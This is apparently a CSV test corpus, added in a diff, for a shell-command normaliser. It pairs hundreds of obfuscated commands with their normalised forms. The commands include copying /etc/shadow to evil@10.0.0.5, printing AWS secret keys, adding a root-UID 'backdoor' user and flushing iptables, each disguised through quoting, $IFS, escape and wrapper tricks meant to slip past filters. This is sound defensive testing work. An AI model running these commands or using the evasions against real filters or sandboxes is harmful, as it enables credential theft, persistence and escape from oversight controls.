+v00503,1,combo+empty+path,restricted,0,,,0,/usr/bin/../bin/pyt``hon3 -c 'import os',/usr/bin/python3 -c import os
+v00504,1,combo+ifs+ansi-c+quotes,ok,1,1,1,0,python3$IFS$9-c 'import os',python3 -c import os
+v00505,1,quotes,ok,1,1,1,0,"""per""l -e 'system(1)'",perl -e system(1)
+v00506,1,quotes,ok,1,1,1,0,"""pe""rl -e 'system(1)'",perl -e system(1)
+v00507,1,ifs,ok,1,1,1,0,perl$IFS$9-e$IFS$9'system(1)',perl -e system(1)
+v00508,1,ifs,ok,1,1,1,0,perl$IFS$9-e 'system(1)',perl -e system(1)
+v00509,1,empty,ok,1,1,1,0,p``erl -e 'system(1)',perl -e system(1)
+v00510,1,empty,ok,1,1,1,0,p$()erl -e 'system(1)',perl -e system(1)
+v00511,1,ansi-c,ok,1,1,1,0,$'\160\145\162\154' -e 'system(1)',perl -e system(1)
+v00512,1,ansi-c,ok,1,1,1,0,$'\x70\x65\x72\x6c' -e 'system(1)',perl -e system(1)
+v00513,1,path,restricted,0,,,0,/usr/bin/../bin/perl -e 'system(1)',/usr/bin/perl -e system(1)
+v00514,1,path,restricted,0,,,0,/usr/bin/perl -e 'system(1)',/usr/bin/perl -e system(1)
+v00515,1,wrapper,ok,1,1,1,0,env FOO=1 perl -e 'system(1)',env FOO=1 perl -e system(1)
+v00516,1,wrapper,ok,1,1,1,0,sudo -n perl -e 'system(1)',sudo -n perl -e system(1)
+v00517,1,chain,ok,1,1,1,0,true && perl -e 'system(1)',true && perl -e system(1)
+v00518,1,chain,ok,1,1,1,0,"true
+perl -e 'system(1)'",true;perl -e system(1)
+v00519,1,chain,ok,1,1,1,0,false || perl -e 'system(1)',false || perl -e system(1)
+v00520,1,var,ok,1,0,0,0,x=pe; y=rl; $x$y -e 'system(1)',x=pe; y=rl; $x$y -e system(1)
+v00521,1,var,ok,1,1,0,0,c=perl; $c -e 'system(1)',c=perl; $c -e system(1)
+v00522,1,brace,ok,1,1,0,0,"{perl,-e,'system(1)'}","{perl,-e,system(1)}"
+v00523,1,subst,ok,1,1,1,0,`echo perl` -e 'system(1)',`echo perl` -e system(1)
+v00524,1,subst,ok,1,1,0,0,$(printf '%s' perl) -e 'system(1)',$(printf %s perl) -e system(1)
+v00525,1,combo+ansi-c+wrapper,ok,1,1,1,0,"sh -c '$'""'""'\160\145\162\154'""'""' -e '""'""'system(1)'""'""''",perl -e system(1)
+v00526,1,combo+quotes+ansi-c+path,restricted,0,,,0,/usr/bin/../bin/'per'l -e 'system(1)',/usr/bin/perl -e system(1)
+v00527,1,combo+ansi-c+chain+path,restricted,0,,,0,//usr//bin/true && $'\x70\x65\x72\x6c' -e 'system(1)',/usr/bin/true && perl -e system(1)
+v00528,1,combo+wrapper+chain,ok,1,1,1,0,true; timeout 5 perl -e 'system(1)',true; timeout 5 perl -e system(1)
+v00529,1,combo+chain+quotes,ok,1,1,1,0,"""tru""e
+perl -e 'system(1)'",true;perl -e system(1)
+v00530,1,combo+path+empty+chain,restricted,0,,,0,(/bin/.$()./bin/perl -e 'system(1)'),(/bin/perl -e system(1))
+v00531,1,quotes,ok,1,1,1,0,s''sh root@10.0.0.5,ssh root@10.0.0.5
+v00532,1,quotes,ok,1,1,1,0,"ss""""h root@10.0.0.5",ssh root@10.0.0.5
+v00533,1,ifs,ok,1,1,1,0,ssh$IFS$9root@10.0.0.5,ssh root@10.0.0.5
+v00534,1,empty,ok,1,1,1,0,s``sh root@10.0.0.5,ssh root@10.0.0.5
+v00535,1,empty,ok,1,1,1,0,ss$()h root@10.0.0.5,ssh root@10.0.0.5
+v00536,1,empty,ok,1,1,1,0,ss${9}h root@10.0.0.5,ssh root@10.0.0.5
+v00537,1,ansi-c,ok,1,1,1,0,$'\x73\x73\x68' root@10.0.0.5,ssh root@10.0.0.5
+v00538,1,ansi-c,ok,1,1,1,0,$'\163\163\150' root@10.0.0.5,ssh root@10.0.0.5
+v00539,1,path,restricted,0,,,0,/bin/../bin/ssh root@10.0.0.5,/bin/ssh root@10.0.0.5
+v00540,1,path,restricted,0,,,0,/usr/bin/ssh root@10.0.0.5,/usr/bin/ssh root@10.0.0.5
+v00541,1,wrapper,ok,1,1,1,0,"eval 'eval '""'""'ssh root@10.0.0.5'""'""''",ssh root@10.0.0.5
+v00542,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'ssh root@10.0.0.5'""'""''",ssh root@10.0.0.5
+v00543,1,wrapper,ok,1,1,1,0,eval 'ssh root@10.0.0.5',ssh root@10.0.0.5
+v00544,1,chain,ok,1,1,1,0,true; ssh root@10.0.0.5,true; ssh root@10.0.0.5
+v00545,1,chain,ok,1,1,1,0,ssh root@10.0.0.5 & wait,ssh root@10.0.0.5 & wait
+v00546,1,chain,ok,1,1,1,0,true && ssh root@10.0.0.5,true && ssh root@10.0.0.5
+v00547,1,var,ok,1,1,0,0,c=ssh; $c root@10.0.0.5,c=ssh; $c root@10.0.0.5
+v00548,1,brace,ok,1,1,0,0,"{ssh,root@10.0.0.5}","{ssh,root@10.0.0.5}"
+v00549,1,subst,ok,1,1,0,0,$(printf '%s' ssh) root@10.0.0.5,$(printf %s ssh) root@10.0.0.5
+v00550,1,subst,ok,1,1,1,0,$(echo ssh) root@10.0.0.5,$(echo ssh) root@10.0.0.5
+v00551,1,combo+wrapper+ifs+ansi-c,ok,1,1,1,0,timeout${IFS}5 ssh root@10.0.0.5,timeout 5 ssh root@10.0.0.5
+v00552,1,combo+empty+wrapper+ifs,ok,1,1,1,0,sudo${IFS}$9-n ss$()h root@10.0.0.5,sudo -n ssh root@10.0.0.5
+v00553,1,combo+ansi-c+chain,ok,1,1,1,0,true && $'\x73\x73\x68' root@10.0.0.5,true && ssh root@10.0.0.5
+v00554,1,combo+empty+ifs+wrapper,ok,1,1,1,0,bash -c 's$()sh${IFS}$9root@10.0.0.5',ssh root@10.0.0.5
+v00555,1,combo+ifs+ansi-c,ok,1,1,1,0,ssh${IFS}$9root@10.0.0.5,ssh root@10.0.0.5
+v00556,1,combo+ifs+chain+path,restricted,1,1,1,0,//usr//bin/true; ssh${IFS}root@10.0.0.5,/usr/bin/true; ssh root@10.0.0.5
+v00557,1,quotes,ok,1,1,1,1,"sc""""p /etc/shadow evil@10.0.0.5:",scp /etc/shadow evil@10.0.0.5:
+v00558,1,quotes,ok,1,1,1,1,sc''p /etc/shadow evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00559,1,quotes,ok,1,1,1,1,'s'cp /etc/shadow evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00560,1,ifs,ok,1,1,1,1,scp${IFS}/etc/shadow${IFS}evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00561,1,ifs,ok,1,1,1,1,scp${IFS}$9/etc/shadow${IFS}$9evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00562,1,empty,ok,1,1,1,1,s$*cp /etc/shadow evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00563,1,empty,ok,1,1,1,1,sc``p /etc/shadow evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00564,1,empty,ok,1,1,1,1,s``cp /etc/shadow evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00565,1,ansi-c,ok,1,1,1,1,$'\x73\x63\x70' /etc/shadow evil@10.0.0.5:,scp /etc/shadow evil@10.0.0.5:
+v00566,1,path,restricted,0,,,1,/usr/./bin/scp /etc/shadow evil@10.0.0.5:,/usr/bin/scp /etc/shadow evil@10.0.0.5:
+v00567,1,path,restricted,0,,,1,/bin/../bin/scp /etc/shadow evil@10.0.0.5:,/bin/scp /etc/shadow evil@10.0.0.5:
+v00568,1,path,restricted,0,,,1,/usr/bin/scp /etc/shadow evil@10.0.0.5:,/usr/bin/scp /etc/shadow evil@10.0.0.5:
+v00569,1,wrapper,ok,1,1,1,1,timeout 5 scp /etc/shadow evil@10.0.0.5:,timeout 5 scp /etc/shadow evil@10.0.0.5:
+v00570,1,wrapper,ok,1,1,1,1,"bash -c 'sh -c '""'""'scp /etc/shadow evil@10.0.0.5:'""'""''",scp /etc/shadow evil@10.0.0.5:
+v00571,1,chain,ok,1,1,1,1,"true
+scp /etc/shadow evil@10.0.0.5:",true;scp /etc/shadow evil@10.0.0.5:
+v00572,1,chain,ok,1,1,1,1,echo a; echo b; scp /etc/shadow evil@10.0.0.5:,echo a; echo b; scp /etc/shadow evil@10.0.0.5:
+v00573,1,chain,ok,1,1,1,1,true && scp /etc/shadow evil@10.0.0.5:,true && scp /etc/shadow evil@10.0.0.5:
+v00574,1,var,ok,1,0,0,1,x=s; y=cp; $x$y /etc/shadow evil@10.0.0.5:,x=s; y=cp; $x$y /etc/shadow evil@10.0.0.5:
+v00575,1,var,ok,1,0,0,1,x=sc; y=p; $x$y /etc/shadow evil@10.0.0.5:,x=sc; y=p; $x$y /etc/shadow evil@10.0.0.5:
+v00576,1,brace,ok,1,1,0,1,"{scp,/etc/shadow,evil@10.0.0.5:}","{scp,/etc/shadow,evil@10.0.0.5:}"
+v00577,1,subst,restricted,1,1,1,1,`echo scp` /etc/shadow evil@10.0.0.5:,`echo scp` /etc/shadow evil@10.0.0.5:
+v00578,1,subst,ok,1,1,0,1,$(printf '%s' scp) /etc/shadow evil@10.0.0.5:,$(printf %s scp) /etc/shadow evil@10.0.0.5:
+v00579,1,combo+quotes+path+ifs,restricted,0,,,1,/usr/bin/../bin/s''cp${IFS}$9/etc/shadow evil@10.0.0.5:,/usr/bin/scp /etc/shadow evil@10.0.0.5:
+v00580,1,combo+ifs+path+chain,ok,1,1,1,1,scp$IFS$9/etc/shadow$IFS$9evil@10.0.0.5: & wait,scp /etc/shadow evil@10.0.0.5: & wait
+v00581,1,combo+path+ansi-c+chain,restricted,1,1,1,1,echo ok | /usr/bin/scp /etc/shadow evil@10.0.0.5:,echo ok | /usr/bin/scp /etc/shadow evil@10.0.0.5:
+v00582,1,combo+chain+ifs+ansi-c,ok,1,1,1,1,{${IFS}$9scp${IFS}$9/etc/shadow${IFS}$9evil@10.0.0.5:;${IFS}$9},{ scp /etc/shadow evil@10.0.0.5:; }
+v00583,1,combo+path+empty+ifs,restricted,0,,,1,/bin/../bi$@n/scp$IFS$9/etc/shadow evil@10.0.0.5:,/bin/scp /etc/shadow evil@10.0.0.5:
+v00584,1,combo+empty+chain,ok,1,1,1,1,echo ok | sc${9}p /etc/shadow evil@10.0.0.5:,echo ok | scp /etc/shadow evil@10.0.0.5:
+v00585,1,quotes,ok,1,1,1,0,"""ta""r czf /tmp/x.tgz /etc",tar czf /tmp/x.tgz /etc
+v00586,1,quotes,ok,1,1,1,0,ta''r czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00587,1,quotes,ok,1,1,1,0,"t""""ar czf /tmp/x.tgz /etc",tar czf /tmp/x.tgz /etc
+v00588,1,ifs,ok,1,1,1,0,tar${IFS}$9czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00589,1,ifs,ok,1,1,1,0,tar${IFS}czf${IFS}/tmp/x.tgz${IFS}/etc,tar czf /tmp/x.tgz /etc
+v00590,1,ifs,ok,1,1,1,0,tar$IFS$9czf$IFS$9/tmp/x.tgz$IFS$9/etc,tar czf /tmp/x.tgz /etc
+v00591,1,empty,ok,1,1,1,0,ta$()r czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00592,1,empty,ok,1,1,1,0,t``ar czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00593,1,ansi-c,ok,1,1,1,0,$'\x74\x61\x72' czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00594,1,ansi-c,ok,1,1,1,0,$'\164\141\162' czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00595,1,path,restricted,0,,,0,/bin/tar czf /tmp/x.tgz /etc,/bin/tar czf /tmp/x.tgz /etc
+v00596,1,path,restricted,0,,,0,/usr/bin/tar czf /tmp/x.tgz /etc,/usr/bin/tar czf /tmp/x.tgz /etc
+v00597,1,path,restricted,0,,,0,/bin/../bin/tar czf /tmp/x.tgz /etc,/bin/tar czf /tmp/x.tgz /etc
+v00598,1,wrapper,ok,1,1,1,0,bash -c 'tar czf /tmp/x.tgz /etc',tar czf /tmp/x.tgz /etc
+v00599,1,wrapper,ok,1,1,1,0,timeout 5 tar czf /tmp/x.tgz /etc,timeout 5 tar czf /tmp/x.tgz /etc
+v00600,1,chain,ok,1,1,1,0,echo ok | tar czf /tmp/x.tgz /etc,echo ok | tar czf /tmp/x.tgz /etc
+v00601,1,var,ok,1,1,0,0,c=tar; $c czf /tmp/x.tgz /etc,c=tar; $c czf /tmp/x.tgz /etc
+v00602,1,brace,ok,1,1,0,0,"{tar,czf,/tmp/x.tgz,/etc}","{tar,czf,/tmp/x.tgz,/etc}"
+v00603,1,subst,ok,1,1,1,0,$(echo tar) czf /tmp/x.tgz /etc,$(echo tar) czf /tmp/x.tgz /etc
+v00604,1,subst,ok,1,1,0,0,$(printf '%s' tar) czf /tmp/x.tgz /etc,$(printf %s tar) czf /tmp/x.tgz /etc
+v00605,1,combo+wrapper+chain,ok,1,1,1,0,env FOO=1 tar czf /tmp/x.tgz /etc & wait,env FOO=1 tar czf /tmp/x.tgz /etc & wait
+v00606,1,combo+ifs+empty,ok,1,1,1,0,tar$IFS$9czf /tmp/x.tgz /etc,tar czf /tmp/x.tgz /etc
+v00607,1,combo+path+empty+quotes,restricted,0,,,0,/usr/$*./bin/tar czf /tmp/x.tgz /etc,/usr/bin/tar czf /tmp/x.tgz /etc
+v00608,1,combo+quotes+empty+path,restricted,0,,,0,"/usr/bin/../bin/""t""ar czf /tmp/x.tgz /etc",/usr/bin/tar czf /tmp/x.tgz /etc
+v00609,1,combo+empty+path+quotes,restricted,0,,,0,/usr/bin/t${9}ar czf /tmp/x.tgz /etc,/usr/bin/tar czf /tmp/x.tgz /etc
+v00610,1,combo+wrapper+quotes,ok,1,1,1,0,"""s""h -c 'tar czf /tmp/x.tgz /etc'",tar czf /tmp/x.tgz /etc
+v00611,1,quotes,ok,0,,,0,"e""""nv",env
+v00612,1,quotes,ok,0,,,0,en''v,env
+v00613,1,quotes,ok,0,,,0,'e'nv,env
+v00614,1,empty,ok,0,,,0,e$()nv,env
+v00615,1,empty,ok,0,,,0,en$()v,env
+v00616,1,ansi-c,ok,0,,,0,$'\x65\x6e\x76',env
+v00617,1,ansi-c,ok,0,,,0,$'\145\156\166',env
+v00618,1,path,restricted,0,,,0,//usr//bin/env,/usr/bin/env
+v00619,1,path,restricted,0,,,0,/bin/../bin/env,/bin/env
+v00620,1,wrapper,ok,0,,,0,bash -c 'sh -c env',env
+v00621,1,wrapper,ok,0,,,0,eval 'eval env',env
+v00622,1,wrapper,ok,0,,,0,sudo env,sudo env
+v00623,1,chain,ok,0,,,0,{ env; },{ env; }
+v00624,1,chain,ok,0,,,0,true; env,true; env
+v00625,1,chain,ok,0,,,0,false || env,false || env
+v00626,1,var,ok,0,,,0,c=env; $c,c=env; $c
+v00627,1,var,ok,0,,,0,x=en; y=v; $x$y,x=en; y=v; $x$y
+v00628,1,subst,ok,1,1,1,0,$(echo env),$(echo env)
+v00629,1,subst,ok,0,,,0,$(printf '%s' env),$(printf %s env)
+v00630,1,subst,ok,1,1,1,0,`echo env`,`echo env`
+v00631,1,combo+ifs+path,restricted,0,,,0,/bin/env,/bin/env
+v00632,1,combo+chain+quotes+ansi-c,ok,0,,,0,"""(env"")",(env)
+v00633,1,combo+ifs+quotes+wrapper,ok,1,1,1,0,sudo -n 'e'nv,sudo -n env
+v00634,1,combo+ifs+path,restricted,0,,,0,/usr/./bin/env,/usr/bin/env
+v00635,1,combo+chain+path,restricted,0,,,0,/usr/./bin/echo ok | env,/usr/bin/echo ok | env
+v00636,1,combo+ifs+chain+empty,ok,0,,,0,"true
+en$@v",true;env
+v00637,1,quotes,ok,1,1,1,1,pri''ntenv AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00638,1,quotes,ok,1,1,1,1,prin''tenv AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00639,1,quotes,ok,1,1,1,1,"""printen""v AWS_SECRET_ACCESS_KEY",printenv AWS_SECRET_ACCESS_KEY
+v00640,1,ifs,ok,1,1,1,1,printenv${IFS}AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00641,1,ifs,ok,1,1,1,1,printenv${IFS}$9AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00642,1,ifs,ok,1,1,1,1,printenv$IFS$9AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00643,1,empty,ok,1,1,1,1,printen``v AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00644,1,empty,ok,1,1,1,1,prin$@tenv AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00645,1,empty,ok,1,1,1,1,prin``tenv AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00646,1,ansi-c,ok,1,1,1,1,$'\160\162\151\156\164\145\156\166' AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00647,1,ansi-c,ok,1,1,1,1,$'\x70\x72\x69\x6e\x74\x65\x6e\x76' AWS_SECRET_ACCESS_KEY,printenv AWS_SECRET_ACCESS_KEY
+v00648,1,path,restricted,0,,,1,/usr/bin/../bin/printenv AWS_SECRET_ACCESS_KEY,/usr/bin/printenv AWS_SECRET_ACCESS_KEY
+v00649,1,path,restricted,0,,,1,//usr//bin/printenv AWS_SECRET_ACCESS_KEY,/usr/bin/printenv AWS_SECRET_ACCESS_KEY
+v00650,1,path,restricted,0,,,1,/bin/printenv AWS_SECRET_ACCESS_KEY,/bin/printenv AWS_SECRET_ACCESS_KEY
+v00651,1,wrapper,ok,1,1,1,1,"bash -c 'sh -c '""'""'printenv AWS_SECRET_ACCESS_KEY'""'""''",printenv AWS_SECRET_ACCESS_KEY
+v00652,1,wrapper,ok,1,1,1,1,sudo -n printenv AWS_SECRET_ACCESS_KEY,sudo -n printenv AWS_SECRET_ACCESS_KEY
+v00653,1,wrapper,ok,1,1,1,1,bash -c 'printenv AWS_SECRET_ACCESS_KEY',printenv AWS_SECRET_ACCESS_KEY
+v00654,1,chain,ok,1,1,1,1,echo ok | printenv AWS_SECRET_ACCESS_KEY,echo ok | printenv AWS_SECRET_ACCESS_KEY
+v00655,1,chain,ok,1,1,1,1,{ printenv AWS_SECRET_ACCESS_KEY; },{ printenv AWS_SECRET_ACCESS_KEY; }
+v00656,1,chain,ok,1,1,1,1,"true
+printenv AWS_SECRET_ACCESS_KEY",true;printenv AWS_SECRET_ACCESS_KEY
+v00657,1,var,ok,1,0,0,1,x=printe; y=nv; $x$y AWS_SECRET_ACCESS_KEY,x=printe; y=nv; $x$y AWS_SECRET_ACCESS_KEY
+v00658,1,var,ok,1,1,0,1,c=printenv; $c AWS_SECRET_ACCESS_KEY,c=printenv; $c AWS_SECRET_ACCESS_KEY
+v00659,1,brace,ok,1,1,0,1,"{printenv,AWS_SECRET_ACCESS_KEY}","{printenv,AWS_SECRET_ACCESS_KEY}"
+v00660,1,subst,ok,1,1,1,1,$(echo printenv) AWS_SECRET_ACCESS_KEY,$(echo printenv) AWS_SECRET_ACCESS_KEY
+v00661,1,subst,ok,1,1,0,1,$(printf '%s' printenv) AWS_SECRET_ACCESS_KEY,$(printf %s printenv) AWS_SECRET_ACCESS_KEY
+v00662,1,subst,ok,1,1,1,1,`echo printenv` AWS_SECRET_ACCESS_KEY,`echo printenv` AWS_SECRET_ACCESS_KEY
+v00663,1,combo+ansi-c+chain+path,restricted,1,1,1,1,"/usr/./bin/true
+$'\160\162\151\156\164\145\156\166' AWS_SECRET_ACCESS_KEY",/usr/bin/true;printenv AWS_SECRET_ACCESS_KEY
+v00664,1,combo+quotes+path,restricted,0,,,1,/bin/print''env AWS_SECRET_ACCESS_KEY,/bin/printenv AWS_SECRET_ACCESS_KEY
+v00665,1,combo+empty+chain+path,restricted,0,,,1,/usr/./bin/p$()rintenv AWS_SECRET_ACCESS_KEY & wait,/usr/bin/printenv AWS_SECRET_ACCESS_KEY & wait
+v00666,1,combo+ansi-c+wrapper,ok,1,1,1,1,"bash -c 'sh -c '""'""'$'""'""'""'""'""'""'""'""'\x70\x72\x69\x6e\x74\x65\x6e\x76'""'""'""'""'""'""'""'""' AWS_SECRET_ACCESS_KEY'""'""''",printenv AWS_SECRET_ACCESS_KEY
+v00667,1,combo+empty+path+wrapper,restricted,0,,,1,nohup /usr/bin/../bin/p$*rintenv AWS_SECRET_ACCESS_KEY,nohup /usr/bin/printenv AWS_SECRET_ACCESS_KEY
+v00668,1,combo+ifs+path,restricted,0,,,1,//usr//bin/printenv${IFS}AWS_SECRET_ACCESS_KEY,/usr/bin/printenv AWS_SECRET_ACCESS_KEY
+v00669,1,quotes,ok,1,1,1,0,"""fi""nd / -perm -4000",find / -perm -4000
+v00670,1,quotes,ok,1,1,1,0,fi\nd / -perm -4000,find / -perm -4000
+v00671,1,ifs,ok,1,1,1,0,find$IFS$9/ -perm -4000,find / -perm -4000
+v00672,1,empty,ok,1,1,1,0,fi$()nd / -perm -4000,find / -perm -4000
+v00673,1,empty,ok,1,1,1,0,fin${9}d / -perm -4000,find / -perm -4000
+v00674,1,empty,ok,1,1,1,0,fin``d / -perm -4000,find / -perm -4000
+v00675,1,ansi-c,ok,1,1,1,0,$'\x66\x69\x6e\x64' / -perm -4000,find / -perm -4000
+v00676,1,ansi-c,ok,1,1,1,0,$'\146\151\156\144' / -perm -4000,find / -perm -4000
+v00677,1,path,restricted,0,,,0,/usr/bin/../bin/find / -perm -4000,/usr/bin/find / -perm -4000
+v00678,1,path,restricted,0,,,0,//usr//bin/find / -perm -4000,/usr/bin/find / -perm -4000
+v00679,1,path,restricted,0,,,0,/bin/find / -perm -4000,/bin/find / -perm -4000
+v00680,1,wrapper,ok,1,1,1,0,eval 'find / -perm -4000',find / -perm -4000
+v00681,1,wrapper,ok,1,1,1,0,env find / -perm -4000,env find / -perm -4000
+v00682,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'find / -perm -4000'""'""''",find / -perm -4000
+v00683,1,chain,ok,1,1,1,0,{ find / -perm -4000; },{ find / -perm -4000; }
+v00684,1,chain,ok,1,1,1,0,(find / -perm -4000),(find / -perm -4000)
+v00685,1,var,ok,1,0,0,0,x=f; y=ind; $x$y / -perm -4000,x=f; y=ind; $x$y / -perm -4000
+v00686,1,var,ok,1,0,0,0,x=fi; y=nd; $x$y / -perm -4000,x=fi; y=nd; $x$y / -perm -4000
+v00687,1,var,ok,1,0,0,0,x=fin; y=d; $x$y / -perm -4000,x=fin; y=d; $x$y / -perm -4000
+v00688,1,brace,ok,1,1,0,0,"{find,/,-perm,-4000}","{find,/,-perm,-4000}"
+v00689,1,subst,ok,1,1,0,0,$(printf '%s' find) / -perm -4000,$(printf %s find) / -perm -4000
+v00690,1,subst,restricted,1,1,1,0,`echo find` / -perm -4000,`echo find` / -perm -4000
+v00691,1,combo+empty+chain+path,restricted,0,,,0,/usr/bin/../bin/f$@ind / -perm -4000 ; true,/usr/bin/find / -perm -4000 ; true
+v00692,1,combo+quotes+empty,ok,1,1,1,0,"fi""""nd / -perm -4000",find / -perm -4000
+v00693,1,combo+wrapper+path,restricted,0,,,0,/bin/../bin/timeout 5 find / -perm -4000,/bin/timeout 5 find / -perm -4000
+v00694,1,combo+ifs+chain+wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'true
+find${IFS}/${IFS}-perm${IFS}-4000'""'""''",true;find / -perm -4000
+v00695,1,combo+wrapper+empty,ok,1,1,1,0,s$@udo -n find / -perm -4000,sudo -n find / -perm -4000
+v00696,1,combo+ansi-c+empty+path,restricted,0,,,0,/usr/bin/$'\146\151\156\144' / -perm -4000,/usr/bin/find / -perm -4000
+v00697,1,quotes,ok,1,1,1,0,iptabl''es -F,iptables -F
+v00698,1,quotes,ok,1,1,1,0,'i'ptables -F,iptables -F
+v00699,1,quotes,ok,1,1,1,0,"i""""ptables -F",iptables -F
+v00700,1,ifs,ok,1,1,1,0,iptables${IFS}$9-F,iptables -F
+v00701,1,ifs,ok,1,1,1,0,iptables${IFS}-F,iptables -F
+v00702,1,empty,ok,1,1,1,0,ip$@tables -F,iptables -F
+v00703,1,empty,ok,1,1,1,0,iptab$*les -F,iptables -F
+v00704,1,empty,ok,1,1,1,0,ip$()tables -F,iptables -F
+v00705,1,ansi-c,ok,1,1,1,0,$'\x69\x70\x74\x61\x62\x6c\x65\x73' -F,iptables -F
+v00706,1,path,restricted,0,,,0,//usr//bin/iptables -F,/usr/bin/iptables -F
+v00707,1,path,restricted,0,,,0,/bin/../bin/iptables -F,/bin/iptables -F
+v00708,1,path,restricted,0,,,0,/bin/iptables -F,/bin/iptables -F
+v00709,1,wrapper,ok,1,1,1,0,sudo iptables -F,sudo iptables -F
+v00710,1,wrapper,ok,1,1,1,0,"eval 'eval '""'""'iptables -F'""'""''",iptables -F
+v00711,1,wrapper,ok,1,1,1,0,eval 'iptables -F',iptables -F
+v00712,1,chain,ok,1,1,1,0,(iptables -F),(iptables -F)
+v00713,1,chain,ok,1,1,1,0,"true
+iptables -F",true;iptables -F
+v00714,1,chain,ok,1,1,1,0,{ iptables -F; },{ iptables -F; }
+v00715,1,var,ok,1,0,0,0,x=iptab; y=les; $x$y -F,x=iptab; y=les; $x$y -F
+v00716,1,var,ok,1,0,0,0,x=ipta; y=bles; $x$y -F,x=ipta; y=bles; $x$y -F
+v00717,1,brace,ok,1,1,0,0,"{iptables,-F}","{iptables,-F}"
+v00718,1,subst,ok,1,1,0,0,$(printf '%s' iptables) -F,$(printf %s iptables) -F
+v00719,1,subst,ok,1,1,1,0,`echo iptables` -F,`echo iptables` -F
+v00720,1,combo+chain+wrapper+path,restricted,0,,,0,/bin/nohup iptables -F & wait,/bin/nohup iptables -F & wait
+v00721,1,combo+ifs+wrapper+path,restricted,0,,,0,"/usr/./bin/eval 'eval '""'""'iptables${IFS}$9-F'""'""''",iptables -F
+v00722,1,combo+path+wrapper+chain,restricted,0,,,0,"eval 'eval '""'""'//usr//bin/iptables -F'""'""'' ; true",/usr/bin/iptables -F ; true
+v00723,1,combo+chain+empty,ok,1,1,1,0,ec``ho a; echo b; iptables -F,echo a; echo b; iptables -F
+v00724,1,combo+path+chain+empty,restricted,0,,,0,{ /usr/bin/../bin/iptables -F; },{ /usr/bin/iptables -F; }
+v00725,1,combo+path+quotes,restricted,0,,,0,//usr//bin/ipta\bles -F,/usr/bin/iptables -F
+v00726,1,quotes,ok,1,1,1,0,"""us""eradd -o -u 0 backdoor",useradd -o -u 0 backdoor
+v00727,1,quotes,ok,1,1,1,0,"user""""add -o -u 0 backdoor",useradd -o -u 0 backdoor
+v00728,1,quotes,ok,1,1,1,0,'userad'd -o -u 0 backdoor,useradd -o -u 0 backdoor
+v00729,1,ifs,ok,1,1,1,0,useradd${IFS}$9-o${IFS}$9-u${IFS}$90${IFS}$9backdoor,useradd -o -u 0 backdoor
+v00730,1,ifs,ok,1,1,1,0,useradd$IFS$9-o -u 0 backdoor,useradd -o -u 0 backdoor
+v00731,1,ifs,ok,1,1,1,0,useradd${IFS}$9-o -u 0 backdoor,useradd -o -u 0 backdoor
+v00732,1,empty,ok,1,1,1,0,u${9}seradd -o -u 0 backdoor,useradd -o -u 0 backdoor
+v00733,1,empty,ok,1,1,1,0,usera$()dd -o -u 0 backdoor,useradd -o -u 0 backdoor
+v00734,1,ansi-c,ok,1,1,1,0,$'\x75\x73\x65\x72\x61\x64\x64' -o -u 0 backdoor,useradd -o -u 0 backdoor
+v00735,1,path,restricted,0,,,0,/usr/bin/../bin/useradd -o -u 0 backdoor,/usr/bin/useradd -o -u 0 backdoor
+v00736,1,path,restricted,0,,,0,/usr/./bin/useradd -o -u 0 backdoor,/usr/bin/useradd -o -u 0 backdoor
+v00737,1,path,restricted,0,,,0,/bin/useradd -o -u 0 backdoor,/bin/useradd -o -u 0 backdoor
+v00738,1,wrapper,ok,1,1,1,0,sudo useradd -o -u 0 backdoor,sudo useradd -o -u 0 backdoor
+v00739,1,wrapper,ok,1,1,1,0,timeout 5 useradd -o -u 0 backdoor,timeout 5 useradd -o -u 0 backdoor
+v00740,1,wrapper,ok,1,1,1,0,sh -c 'useradd -o -u 0 backdoor',useradd -o -u 0 backdoor
+v00741,1,chain,ok,1,1,1,0,useradd -o -u 0 backdoor & wait,useradd -o -u 0 backdoor & wait
+v00742,1,chain,ok,1,1,1,0,true && useradd -o -u 0 backdoor,true && useradd -o -u 0 backdoor
+v00743,1,var,ok,1,1,0,0,c=useradd; $c -o -u 0 backdoor,c=useradd; $c -o -u 0 backdoor
+v00744,1,var,ok,1,0,0,0,x=usera; y=dd; $x$y -o -u 0 backdoor,x=usera; y=dd; $x$y -o -u 0 backdoor
+v00745,1,brace,ok,1,1,0,0,"{useradd,-o,-u,0,backdoor}","{useradd,-o,-u,0,backdoor}"
+v00746,1,subst,ok,1,1,0,0,$(printf '%s' useradd) -o -u 0 backdoor,$(printf %s useradd) -o -u 0 backdoor
+v00747,1,subst,ok,1,1,1,0,`echo useradd` -o -u 0 backdoor,`echo useradd` -o -u 0 backdoor
+v00748,1,combo+chain+path,restricted,1,1,1,0,"/bin/../bin/true
+useradd -o -u 0 backdoor",/bin/true;useradd -o -u 0 backdoor
